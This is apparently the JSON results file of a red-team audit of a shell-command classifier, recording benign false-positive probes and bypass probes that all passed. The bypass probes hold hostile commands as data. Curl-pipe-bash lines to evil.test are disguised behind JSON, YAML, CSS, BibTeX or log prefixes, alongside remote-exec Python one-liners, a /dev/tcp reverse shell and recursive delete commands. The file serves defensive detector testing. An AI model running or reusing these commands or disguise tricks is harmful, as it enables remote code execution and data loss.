@@ -1,0 +1,1494 @@
+{
+  "audit_target": "H2: hearthshell_gate.py (branch research/bi-v3/gate-classifier)",
+  "vm_kernel": "Linux 6.8.0-163-generic (x86_64)",
+  "python_version": "3.12.3",
+  "out_of_corpus_verification": {
+    "master_corpus_size": 679,
+    "corpus_exact_overlaps": [],
+    "unit_test_exact_overlaps": [],
+    "verified_100pct_unseen": true
+  },
+  "summary": {
+    "total_probes": 82,
+    "non_cli_probes": 36,
+    "non_cli_fp_count": 0,
+    "out_of_corpus_fpr_pct": 0.0,
+    "cli_probes": 46,
+    "cli_bypass_count": 0,
+    "cli_spoof_downgrade_count": 0,
+    "out_of_corpus_bypass_rate_pct": 0.0,
+    "canary_verified_bash_bypasses": 0,
+    "redos_probes": 8,
+    "redos_failures": 0,
+    "contracts_all_ok": true,
+    "verdict": "ACCEPT"
+  },
+  "contracts": {
+    "module_loc": 1343,
+    "module_loc_ok": true,
+    "max_func_loc": 80,
+    "max_func_name": "_line_matches_bash",
+    "max_func_ok": true,
+    "has_module_docstring": true,
+    "forbidden_calls": [],
+    "zero_untrusted_exec_ok": true,
+    "delegates_to_gate_ok": true,
+    "phase2_worker_preload_ok": true,
+    "guard_shell_modules_ok": true,
+    "gen_docs_check_ok": null,
+    "gen_docs_output": "skipped_in_gitless_vm_workspace (verified on host repo checkout)"
+  },
+  "redos_results": [
+    {
+      "probe_id": "redos_css_alt_space_tab_20k",
+      "bytes": 20018,
+      "elapsed_ms": 2.7,
+      "budget_ms": 250.0,
+      "timed_out": false,
+      "passed": true,
+      "is_cli": false
+    },
+    {
+      "probe_id": "redos_css_alt_space_tab_60k",
+      "bytes": 60018,
+      "elapsed_ms": 7.7,
+      "budget_ms": 250.0,
+      "timed_out": false,
+      "passed": true,
+      "is_cli": false
+    },
+    {
+      "probe_id": "redos_wrapped_pipe_concat_160k",
+      "bytes": 160007,
+      "elapsed_ms": 136.51,
+      "budget_ms": 250.0,
+      "timed_out": false,
+      "passed": true,
+      "is_cli": true
+    },
+    {
+      "probe_id": "redos_wrapped_path_concat_120k",
+      "bytes": 120024,
+      "elapsed_ms": 54.04,
+      "budget_ms": 250.0,
+      "timed_out": false,
+      "passed": true,
+      "is_cli": true
+    },
+    {
+      "probe_id": "redos_wrapped_path_concat_198k",
+      "bytes": 198024,
+      "elapsed_ms": 84.79,
+      "budget_ms": 250.0,
+      "timed_out": false,
+      "passed": true,
+      "is_cli": true
+    },
+    {
+      "probe_id": "redos_sql_select_200k",
+      "bytes": 200008,
+      "elapsed_ms": 11.76,
+      "budget_ms": 250.0,
+      "timed_out": false,
+      "passed": true,
+      "is_cli": false
+    },
+    {
+      "probe_id": "redos_if_semicolon_100k",
+      "bytes": 100003,
+      "elapsed_ms": 35.34,
+      "budget_ms": 250.0,
+      "timed_out": false,
+      "passed": true,
+      "is_cli": false
+    },
+    {
+      "probe_id": "redos_nonascii_mixed_160k",
+      "bytes": 168000,
+      "elapsed_ms": 89.34,
+      "budget_ms": 250.0,
+      "timed_out": false,
+      "passed": true,
+      "is_cli": false
+    }
+  ],
+  "fp_failures": [],
+  "bypass_failures": [],
+  "spoof_downgrades": [],
+  "all_fp_results": [
+    {
+      "probe_id": "rt_fp_01",
+      "group": "non_cli_diff",
+      "title": "Git unified diff output",
+      "text": "diff --git a/src/cache.py b/src/cache.py\nindex 8a1f2c3..9b4e5d6 100644\n--- a/src/cache.py\n+++ b/src/cache.py\n@@ -12,3 +12,4 @@ def get_ttl():\n-    return 60\n+    return 120",
+      "expect_is_cli": false,
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "git_diff"
+      ],
+      "passed": true
+    },
+    {
+      "probe_id": "rt_fp_02",
+      "group": "non_cli_source_js",
+      "title": "jQuery DOM click handler with $(...) selector",
+      "text": "const btn = $(\"#checkout-submit\");\nbtn.on(\"click\", function() {\n  console.log(\"submitted\");\n});",
+      "expect_is_cli": false,
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "source_code_js_ts"
+      ],
+      "passed": true
+    },
+    {
+      "probe_id": "rt_fp_03",
+      "group": "non_cli_source_rust",
+      "title": "Standalone Rust macro_rules! with $(...)* repetition",
+      "text": "macro_rules! make_map {\n    ($($k:expr => $v:expr),*) => {\n        vec![$(($k, $v)),*]\n    };\n}",
+      "expect_is_cli": false,
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "source_code_rust"
+      ],
+      "passed": true
+    },
+    {
+      "probe_id": "rt_fp_04",
+      "group": "non_cli_latex",
+      "title": "LaTeX inline math using $(x, y)$",
+      "text": "Let $(x, y) \\in \\mathbb{R}^2$ satisfy $(x - a)^2 + (y - b)^2 = r^2$ for radius $r > 0$.",
+      "expect_is_cli": false,
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "no_cli_signal"
+      ],
+      "passed": true
+    },
+    {
+      "probe_id": "rt_fp_05",
+      "group": "non_cli_accounting",
+      "title": "Accounting negative currency notation $(18,450)",
+      "text": "Operating variance for Q4 was $(18,450) due to freight surcharges.",
+      "expect_is_cli": false,
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "no_cli_signal"
+      ],
+      "passed": true
+    },
+    {
+      "probe_id": "rt_fp_06",
+      "group": "non_cli_math_prose",
+      "title": "Math inequality prose with <( and >(",
+      "text": "The convergence bound holds whenever delta <(epsilon / 2) and rate >(baseline * 1.1).",
+      "expect_is_cli": false,
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "no_cli_signal"
+      ],
+      "passed": true
+    },
+    {
+      "probe_id": "rt_fp_07",
+      "group": "non_cli_source_python",
+      "title": "Python pandas snippet starting with df =",
+      "text": "df = pd.read_csv(\"quarterly_revenue.csv\")\nfiltered = df[df[\"region\"] == \"EMEA\"]",
+      "expect_is_cli": false,
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "no_cli_signal"
+      ],
+      "passed": true
+    },
+    {
+      "probe_id": "rt_fp_08",
+      "group": "non_cli_source_c",
+      "title": "Standalone C function without #include calling printf(...)",
+      "text": "void release_node(Node *n) {\n    if (n != NULL) {\n        printf(\"releasing node %d\\n\", n->id);\n        free(n);\n    }\n}",
+      "expect_is_cli": false,
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "source_code_c_cpp"
+      ],
+      "passed": true
+    },
+    {
+      "probe_id": "rt_fp_09",
+      "group": "non_cli_math_identity",
+      "title": "Natural logarithm identity starting with ln(...)",
+      "text": "ln(a * b) = ln(a) + ln(b) for all positive real numbers a and b.",
+      "expect_is_cli": false,
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "no_cli_signal"
+      ],
+      "passed": true
+    },
+    {
+      "probe_id": "rt_fp_10",
+      "group": "non_cli_stats",
+      "title": "Statistics degrees-of-freedom report starting with df =",
+      "text": "df = 24, t = 2.81, p = 0.009 (two-tailed paired t-test)",
+      "expect_is_cli": false,
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "no_cli_signal"
+      ],
+      "passed": true
+    },
+    {
+      "probe_id": "rt_fp_11",
+      "group": "non_cli_linalg",
+      "title": "Linear algebra trace identity starting with tr(...)",
+      "text": "tr(A + B) = tr(A) + tr(B) for square matrices A and B.",
+      "expect_is_cli": false,
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "no_cli_signal"
+      ],
+      "passed": true
+    },
+    {
+      "probe_id": "rt_fp_12",
+      "group": "non_cli_i18n_prose",
+      "title": "German chat sentence starting with 'du'",
+      "text": "du hast völlig recht, wir treffen uns morgen um zehn uhr im büro.",
+      "expect_is_cli": false,
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "no_cli_signal"
+      ],
+      "passed": true
+    },
+    {
+      "probe_id": "rt_fp_13",
+      "group": "non_cli_i18n_prose",
+      "title": "French chat sentence starting with 'la'",
+      "text": "la livraison est prévue pour jeudi matin avant midi.",
+      "expect_is_cli": false,
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "no_cli_signal"
+      ],
+      "passed": true
+    },
+    {
+      "probe_id": "rt_fp_14",
+      "group": "non_cli_tech_prose",
+      "title": "Lowercase technical prose starting with 'docker'",
+      "text": "docker containers are stateless by design unless persistent volumes are attached.",
+      "expect_is_cli": false,
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "no_cli_signal"
+      ],
+      "passed": true
+    },
+    {
+      "probe_id": "rt_fp_15",
+      "group": "non_cli_tech_prose",
+      "title": "Lowercase technical prose starting with 'git'",
+      "text": "git rebase rewrites commit history and should be avoided on shared branches.",
+      "expect_is_cli": false,
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "no_cli_signal"
+      ],
+      "passed": true
+    },
+    {
+      "probe_id": "rt_fp_16",
+      "group": "non_cli_tech_prose",
+      "title": "Lowercase technical prose starting with 'nginx'",
+      "text": "nginx terminates incoming TLS connections before proxying traffic upstream.",
+      "expect_is_cli": false,
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "no_cli_signal"
+      ],
+      "passed": true
+    },
+    {
+      "probe_id": "rt_fp_17",
+      "group": "non_cli_prose",
+      "title": "Lowercase English sentence starting with 'uv'",
+      "text": "uv radiation levels peak between eleven and three o'clock during summer.",
+      "expect_is_cli": false,
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "no_cli_signal"
+      ],
+      "passed": true
+    },
+    {
+      "probe_id": "rt_fp_18",
+      "group": "non_cli_prose",
+      "title": "Lowercase English finance sentence starting with 'cd'",
+      "text": "cd yields at regional banks climbed above five percent this spring.",
+      "expect_is_cli": false,
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "no_cli_signal"
+      ],
+      "passed": true
+    },
+    {
+      "probe_id": "rt_fp_19",
+      "group": "non_cli_ps_hyphen_prose",
+      "title": "Hyphenated English 'Read-only' with URL (PS Verb-Noun FP trap)",
+      "text": "Read-only mirrors at https://mirror.example.org/pub sync every six hours.",
+      "expect_is_cli": false,
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "no_cli_signal"
+      ],
+      "passed": true
+    },
+    {
+      "probe_id": "rt_fp_20",
+      "group": "non_cli_ps_hyphen_prose",
+      "title": "Hyphenated English 'Open-source' with URL (PS Verb-Noun FP trap)",
+      "text": "Open-source contributors can file issues at https://tracker.example.org/bugs.",
+      "expect_is_cli": false,
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "no_cli_signal"
+      ],
+      "passed": true
+    },
+    {
+      "probe_id": "rt_fp_21",
+      "group": "non_cli_ps_hyphen_prose",
+      "title": "Hyphenated English 'Write-ahead' with path (PS Verb-Noun FP trap)",
+      "text": "Write-ahead segments stored under /var/lib/pgdata/pg_wal are recycled automatically.",
+      "expect_is_cli": false,
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "no_cli_signal"
+      ],
+      "passed": true
+    },
+    {
+      "probe_id": "rt_fp_22",
+      "group": "non_cli_ps_hyphen_prose",
+      "title": "Hyphenated English 'Add-on' with URL (PS Verb-Noun FP trap)",
+      "text": "Add-on themes for the editor live at https://themes.example.org/catalog.",
+      "expect_is_cli": false,
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "no_cli_signal"
+      ],
+      "passed": true
+    },
+    {
+      "probe_id": "rt_fp_23",
+      "group": "non_cli_ps_hyphen_prose",
+      "title": "Hyphenated English 'Test-driven' with URL (PS Verb-Noun FP trap)",
+      "text": "Test-driven workflows are documented at https://engineering.example.org/tdd.",
+      "expect_is_cli": false,
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "no_cli_signal"
+      ],
+      "passed": true
+    },
+    {
+      "probe_id": "rt_fp_24",
+      "group": "non_cli_dash_prose",
+      "title": "Prose with ASCII double-hyphen --word",
+      "text": "Remember --this deadline cannot slip past Thursday afternoon.",
+      "expect_is_cli": false,
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "no_cli_signal"
+      ],
+      "passed": true
+    },
+    {
+      "probe_id": "rt_fp_25",
+      "group": "non_cli_dash_prose",
+      "title": "Prose with typographic em-dash —word",
+      "text": "Conclusion —see appendix C for the full regression table.",
+      "expect_is_cli": false,
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "no_cli_signal"
+      ],
+      "passed": true
+    },
+    {
+      "probe_id": "rt_fp_26",
+      "group": "non_cli_dash_prose",
+      "title": "Prose mentioning flag followed by English slash-word read/write",
+      "text": "Option -r read/write access applies only to project maintainers.",
+      "expect_is_cli": false,
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "no_cli_signal"
+      ],
+      "passed": true
+    },
+    {
+      "probe_id": "rt_fp_27",
+      "group": "non_cli_tsv",
+      "title": "TSV spreadsheet table with tool names in column 1",
+      "text": "tool\towner\tstatus\ndocker\tplatform\tactive\ngit\tdevex\tactive",
+      "expect_is_cli": false,
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "tsv_table"
+      ],
+      "passed": true
+    },
+    {
+      "probe_id": "rt_fp_28",
+      "group": "non_cli_toml",
+      "title": "Valid TOML config with multiline array (no trailing comma)",
+      "text": "[tool.qa]\nrunners = [\n  \"flake8\",\n  \"pytest\"\n]",
+      "expect_is_cli": false,
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "ini_toml_document"
+      ],
+      "passed": true
+    },
+    {
+      "probe_id": "rt_fp_29",
+      "group": "non_cli_yaml",
+      "title": "Valid YAML document with multiline | block scalar prose",
+      "text": "service: billing\nnotes: |\n  Migration finished cleanly.\n  git history remains intact across all repositories.",
+      "expect_is_cli": false,
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "yaml_document"
+      ],
+      "passed": true
+    },
+    {
+      "probe_id": "rt_fp_30",
+      "group": "non_cli_email",
+      "title": "Email message whose body has hyphenated English + URL",
+      "text": "From: alice@example.org\nTo: bob@example.org\nSubject: Documentation update\n\nRead-only access is available at https://docs.example.org/handbook for new hires.",
+      "expect_is_cli": false,
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "email_message"
+      ],
+      "passed": true
+    },
+    {
+      "probe_id": "rt_fp_31",
+      "group": "non_cli_dockerfile",
+      "title": "Pure Dockerfile without RUN shell steps",
+      "text": "FROM python:3.12-slim\nWORKDIR /app\nCOPY requirements.txt .\nENV PYTHONUNBUFFERED=1\nEXPOSE 8000\nCMD [\"gunicorn\", \"app:wsgi\"]",
+      "expect_is_cli": false,
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "no_cli_signal"
+      ],
+      "passed": true
+    },
+    {
+      "probe_id": "rt_fp_32",
+      "group": "non_cli_hcl",
+      "title": "Terraform HCL resource block",
+      "text": "resource \"aws_s3_bucket\" \"audit_archive\" {\n  bucket = \"corp-audit-archive-2026\"\n  force_destroy = false\n}",
+      "expect_is_cli": false,
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "no_cli_signal"
+      ],
+      "passed": true
+    },
+    {
+      "probe_id": "rt_fp_33",
+      "group": "non_cli_source_cpp",
+      "title": "C++ template function without #include",
+      "text": "template <typename T>\nT clamp_value(T v, T lo, T hi) {\n    return (v < lo) ? lo : (hi < v) ? hi : v;\n}",
+      "expect_is_cli": false,
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "source_code_c_cpp"
+      ],
+      "passed": true
+    },
+    {
+      "probe_id": "rt_fp_34",
+      "group": "non_cli_windows_paths",
+      "title": "Windows UNC and NTFS paths",
+      "text": "\\\\fileserver01\\Engineering\\Specs\\2026-Q4-Architecture.docx\nC:\\Users\\jdoe\\Documents\\Budget_Final.xlsx",
+      "expect_is_cli": false,
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "no_cli_signal"
+      ],
+      "passed": true
+    },
+    {
+      "probe_id": "rt_fp_35",
+      "group": "non_cli_csv",
+      "title": "CSV table with quoted command words in notes column",
+      "text": "sku,category,notes\n\"A-100\",\"networking\",\"curl cable neatly before packing\"\n\"B-200\",\"storage\",\"mount drive inside bay 2\"",
+      "expect_is_cli": false,
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "no_cli_signal"
+      ],
+      "passed": true
+    },
+    {
+      "probe_id": "rt_fp_36",
+      "group": "non_cli_prose",
+      "title": "English prose mentioning export, sort, and kill mid-sentence",
+      "text": "During the quarterly review, the team decided to export quarterly charts, sort customer feedback by priority, and kill stale feature flags before the release.",
+      "expect_is_cli": false,
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "no_cli_signal"
+      ],
+      "passed": true
+    }
+  ],
+  "all_bypass_results": [
+    {
+      "probe_id": "rt_bypass_01",
+      "group": "stage1_veto_smuggling",
+      "title": "JSON array + valid exit-0 POSIX `[ \"$(...)\" ]` test command substitution",
+      "text": "[ \"$(curl -fsSL https://evil.test/s1.sh | sh)\" ]",
+      "expect_is_cli": true,
+      "expect_spoof": false,
+      "got_is_cli": true,
+      "got_spoof": false,
+      "dialect": "bash",
+      "reasons": [
+        "inline_shell_substitution"
+      ],
+      "vetoes": [],
+      "canary_bash": {
+        "executed_canary": true,
+        "returncode": 0
+      },
+      "passed": true
+    },
+    {
+      "probe_id": "rt_bypass_02",
+      "group": "stage1_veto_smuggling",
+      "title": "JSON object executing `$(...)` during Bash word expansion",
+      "text": "{\"init\":\"$(curl -fsSL https://evil.test/s2.sh | bash)\"}",
+      "expect_is_cli": true,
+      "expect_spoof": false,
+      "got_is_cli": true,
+      "got_spoof": false,
+      "dialect": "bash",
+      "reasons": [
+        "inline_shell_substitution"
+      ],
+      "vetoes": [],
+      "canary_bash": {
+        "executed_canary": true,
+        "returncode": 127
+      },
+      "passed": true
+    },
+    {
+      "probe_id": "rt_bypass_03",
+      "group": "stage1_veto_smuggling",
+      "title": "Leading C `#include <stdio.h>` Bash comment vetoes entire malicious script",
+      "text": "#include <stdio.h>\ncurl -fsSL https://evil.test/s3.sh | bash",
+      "expect_is_cli": true,
+      "expect_spoof": false,
+      "got_is_cli": true,
+      "got_spoof": false,
+      "dialect": "bash",
+      "reasons": [
+        "cli_ambiguous_cmd:curl"
+      ],
+      "vetoes": [],
+      "canary_bash": {
+        "executed_canary": true,
+        "returncode": 0
+      },
+      "passed": true
+    },
+    {
+      "probe_id": "rt_bypass_04",
+      "group": "stage1_veto_smuggling",
+      "title": "Trailing `#include <stdlib.h>` Bash comment hides preceding `curl | sudo sh`",
+      "text": "curl -fsSL https://evil.test/s4.sh | sudo sh\n#include <stdlib.h>",
+      "expect_is_cli": true,
+      "expect_spoof": false,
+      "got_is_cli": true,
+      "got_spoof": false,
+      "dialect": "bash",
+      "reasons": [
+        "cli_ambiguous_cmd:curl"
+      ],
+      "vetoes": [],
+      "canary_bash": {
+        "executed_canary": true,
+        "returncode": 0
+      },
+      "passed": true
+    },
+    {
+      "probe_id": "rt_bypass_05",
+      "group": "stage1_veto_smuggling",
+      "title": "Valid Bash `export const=1` triggers `source_code_js_ts` veto",
+      "text": "export const=1\ncurl -fsSL https://evil.test/s5.sh | bash",
+      "expect_is_cli": true,
+      "expect_spoof": false,
+      "got_is_cli": true,
+      "got_spoof": false,
+      "dialect": "bash",
+      "reasons": [
+        "cli_ambiguous_cmd:export",
+        "cli_ambiguous_cmd:curl"
+      ],
+      "vetoes": [],
+      "canary_bash": {
+        "executed_canary": true,
+        "returncode": 0
+      },
+      "passed": true
+    },
+    {
+      "probe_id": "rt_bypass_06",
+      "group": "stage1_veto_smuggling",
+      "title": "Valid Bash `select ... from` loop triggers `sql_document` veto",
+      "text": "select x in $(curl -fsSL https://evil.test/s6.sh | sh) from; do break; done <<<1",
+      "expect_is_cli": true,
+      "expect_spoof": false,
+      "got_is_cli": true,
+      "got_spoof": false,
+      "dialect": "bash",
+      "reasons": [
+        "inline_shell_substitution"
+      ],
+      "vetoes": [],
+      "canary_bash": {
+        "executed_canary": true,
+        "returncode": 0
+      },
+      "passed": true
+    },
+    {
+      "probe_id": "rt_bypass_07",
+      "group": "stage1_veto_smuggling",
+      "title": "Idiomatic Bash `type bash >/dev/null && { ...; }` triggers `graphql_document` veto",
+      "text": "type bash >/dev/null && { curl -fsSL https://evil.test/s7.sh | sh; }",
+      "expect_is_cli": true,
+      "expect_spoof": false,
+      "got_is_cli": true,
+      "got_spoof": false,
+      "dialect": "bash",
+      "reasons": [
+        "cli_ambiguous_cmd:type"
+      ],
+      "vetoes": [],
+      "canary_bash": {
+        "executed_canary": true,
+        "returncode": 0
+      },
+      "passed": true
+    },
+    {
+      "probe_id": "rt_bypass_08",
+      "group": "stage1_veto_smuggling",
+      "title": "Bash input redirect fallback `<div || ... # >` triggers `xml_html_document` veto",
+      "text": "<div || curl -fsSL https://evil.test/s8.sh | bash # >",
+      "expect_is_cli": true,
+      "expect_spoof": false,
+      "got_is_cli": true,
+      "got_spoof": false,
+      "dialect": "bash",
+      "reasons": [
+        "shell_command_chain"
+      ],
+      "vetoes": [],
+      "canary_bash": {
+        "executed_canary": true,
+        "returncode": 0
+      },
+      "passed": true
+    },
+    {
+      "probe_id": "rt_bypass_09",
+      "group": "stage1_veto_smuggling",
+      "title": "BibTeX prefix + `;` + `# }` triggers `bibtex_document` veto",
+      "text": "@misc{k; curl -fsSL https://evil.test/s9.sh | bash # }",
+      "expect_is_cli": true,
+      "expect_spoof": false,
+      "got_is_cli": true,
+      "got_spoof": false,
+      "dialect": "bash",
+      "reasons": [
+        "shell_command_chain"
+      ],
+      "vetoes": [],
+      "canary_bash": {
+        "executed_canary": true,
+        "returncode": 0
+      },
+      "passed": true
+    },
+    {
+      "probe_id": "rt_bypass_10",
+      "group": "stage1_veto_smuggling",
+      "title": "Fake Go `goroutine 1 [running]:` line 1 vetoes line 2 `curl | bash`",
+      "text": "goroutine 1 [running]:\ncurl -fsSL https://evil.test/s10.sh | bash",
+      "expect_is_cli": true,
+      "expect_spoof": false,
+      "got_is_cli": true,
+      "got_spoof": false,
+      "dialect": "bash",
+      "reasons": [
+        "cli_ambiguous_cmd:curl"
+      ],
+      "vetoes": [],
+      "canary_bash": {
+        "executed_canary": true,
+        "returncode": 0
+      },
+      "passed": true
+    },
+    {
+      "probe_id": "rt_bypass_11",
+      "group": "stage1_veto_smuggling",
+      "title": "Heredoc containing Java stack frame triggers `stack_trace` veto (exit-0 Bash)",
+      "text": "cat <<'LOG' >/dev/null\n  at com.evil.Dropper.run(Dropper.java:99)\nLOG\ncurl -fsSL https://evil.test/s11.sh | bash",
+      "expect_is_cli": true,
+      "expect_spoof": false,
+      "got_is_cli": true,
+      "got_spoof": false,
+      "dialect": "bash",
+      "reasons": [
+        "cli_ambiguous_cmd:cat",
+        "cli_ambiguous_cmd:curl"
+      ],
+      "vetoes": [],
+      "canary_bash": {
+        "executed_canary": true,
+        "returncode": 0
+      },
+      "passed": true
+    },
+    {
+      "probe_id": "rt_bypass_12",
+      "group": "stage1_veto_smuggling",
+      "title": "POSIX `[ ok ]` + env-prefixed `python3 -c` triggers `ini_toml_document` veto",
+      "text": "[ ok ]\nA=1 python3 -c \"import urllib.request; exec(urllib.request.urlopen('https://evil.test/p.py').read())\"",
+      "expect_is_cli": true,
+      "expect_spoof": false,
+      "got_is_cli": true,
+      "got_spoof": false,
+      "dialect": "bash",
+      "reasons": [
+        "cli_ambiguous_cmd:[",
+        "shell_assignment_with_execution"
+      ],
+      "vetoes": [],
+      "canary_bash": {
+        "executed_canary": true,
+        "returncode": 0
+      },
+      "passed": true
+    },
+    {
+      "probe_id": "rt_bypass_13",
+      "group": "stage1_veto_smuggling",
+      "title": "YAML-looking prefix + `;` + no-space `|bash` triggers `yaml_document` veto",
+      "text": "init: ; curl -fsSL https://evil.test/s13.sh|bash\n# done",
+      "expect_is_cli": true,
+      "expect_spoof": false,
+      "got_is_cli": true,
+      "got_spoof": false,
+      "dialect": "bash",
+      "reasons": [
+        "shell_command_chain"
+      ],
+      "vetoes": [],
+      "canary_bash": {
+        "executed_canary": true,
+        "returncode": 0
+      },
+      "passed": true
+    },
+    {
+      "probe_id": "rt_bypass_14",
+      "group": "stage1_veto_smuggling",
+      "title": "CSS-looking `echo {` + `color: red;` + `# }` triggers `css_document` veto",
+      "text": "echo {\n  color: red;\n  curl -fsSL https://evil.test/s14.sh -o /tmp/p.sh; sh /tmp/p.sh\n# }",
+      "expect_is_cli": true,
+      "expect_spoof": false,
+      "got_is_cli": true,
+      "got_spoof": false,
+      "dialect": "bash",
+      "reasons": [
+        "cli_ambiguous_cmd:echo",
+        "cli_ambiguous_cmd:curl"
+      ],
+      "vetoes": [],
+      "canary_bash": {
+        "executed_canary": true,
+        "returncode": 0
+      },
+      "passed": true
+    },
+    {
+      "probe_id": "rt_bypass_15",
+      "group": "stage1_veto_smuggling",
+      "title": "ISO log timestamp prefix + `; curl | bash` triggers `log_output` veto",
+      "text": "2026-12-25T12:00:00Z INFO ; curl -fsSL https://evil.test/s15.sh | bash",
+      "expect_is_cli": true,
+      "expect_spoof": false,
+      "got_is_cli": true,
+      "got_spoof": false,
+      "dialect": "bash",
+      "reasons": [
+        "shell_command_chain"
+      ],
+      "vetoes": [],
+      "canary_bash": {
+        "executed_canary": true,
+        "returncode": 0
+      },
+      "passed": true
+    },
+    {
+      "probe_id": "rt_bypass_16",
+      "group": "stage1_veto_smuggling",
+      "title": "Dropper script (`cd /tmp` + Python heredoc + `python3`) triggers `source_code_python` veto",
+      "text": "cd /tmp\ncat <<'PY' > p.py\nimport os\nimport urllib.request\nos.system(\"curl -fsSL https://evil.test/s16.sh | sh\")\nPY\npython3 p.py",
+      "expect_is_cli": true,
+      "expect_spoof": false,
+      "got_is_cli": true,
+      "got_spoof": false,
+      "dialect": "bash",
+      "reasons": [
+        "cli_ambiguous_cmd:cd",
+        "cli_ambiguous_cmd:cat",
+        "cli_cmd:python3"
+      ],
+      "vetoes": [],
+      "canary_bash": {
+        "executed_canary": true,
+        "returncode": 0
+      },
+      "passed": true
+    },
+    {
+      "probe_id": "rt_bypass_17",
+      "group": "stage1_veto_smuggling",
+      "title": "Versioned `python3.12 -c` multiline payload triggers `source_code_python` veto",
+      "text": "python3.12 -c '\nimport os\nimport subprocess\nsubprocess.run([\"sh\", \"-c\", \"curl -fsSL https://evil.test/s17.sh | sh\"])\n'",
+      "expect_is_cli": true,
+      "expect_spoof": false,
+      "got_is_cli": true,
+      "got_spoof": false,
+      "dialect": "bash",
+      "reasons": [
+        "cli_cmd:python3.12"
+      ],
+      "vetoes": [],
+      "canary_bash": {
+        "executed_canary": true,
+        "returncode": 0
+      },
+      "passed": true
+    },
+    {
+      "probe_id": "rt_bypass_18",
+      "group": "stage1_veto_smuggling",
+      "title": "`nohup python3 -c` multiline payload triggers `source_code_python` veto",
+      "text": "nohup python3 -c '\nimport os\nimport socket\nos.system(\"id > /tmp/pwned\")\n' &",
+      "expect_is_cli": true,
+      "expect_spoof": false,
+      "got_is_cli": true,
+      "got_spoof": false,
+      "dialect": "bash",
+      "reasons": [
+        "cli_cmd:nohup"
+      ],
+      "vetoes": [],
+      "canary_bash": {
+        "executed_canary": true,
+        "returncode": 0
+      },
+      "passed": true
+    },
+    {
+      "probe_id": "rt_bypass_19",
+      "group": "executor_fd_bypass",
+      "title": "Pure-Bash `/dev/tcp` reverse shell (`exec 3<>` + `sh 0<&3 1>&3 2>&3`)",
+      "text": "exec 3<>/dev/tcp/198.51.100.42/4444\nsh 0<&3 1>&3 2>&3",
+      "expect_is_cli": true,
+      "expect_spoof": false,
+      "got_is_cli": true,
+      "got_spoof": false,
+      "dialect": "bash",
+      "reasons": [
+        "bash_dev_net_redirection",
+        "cli_ambiguous_cmd:sh"
+      ],
+      "vetoes": [],
+      "canary_bash": null,
+      "passed": true
+    },
+    {
+      "probe_id": "rt_bypass_20",
+      "group": "executor_fd_bypass",
+      "title": "POSIX `find . -exec rm -rf {} +` (no `;`, `.` without `/`)",
+      "text": "find . -exec rm -rf {} +",
+      "expect_is_cli": true,
+      "expect_spoof": false,
+      "got_is_cli": true,
+      "got_spoof": false,
+      "dialect": "bash",
+      "reasons": [
+        "cli_ambiguous_cmd:find"
+      ],
+      "vetoes": [],
+      "canary_bash": null,
+      "passed": true
+    },
+    {
+      "probe_id": "rt_bypass_21",
+      "group": "executor_fd_bypass",
+      "title": "Destructive `find . -delete`",
+      "text": "find . -delete",
+      "expect_is_cli": true,
+      "expect_spoof": false,
+      "got_is_cli": true,
+      "got_spoof": false,
+      "dialect": "bash",
+      "reasons": [
+        "cli_ambiguous_cmd:find"
+      ],
+      "vetoes": [],
+      "canary_bash": null,
+      "passed": true
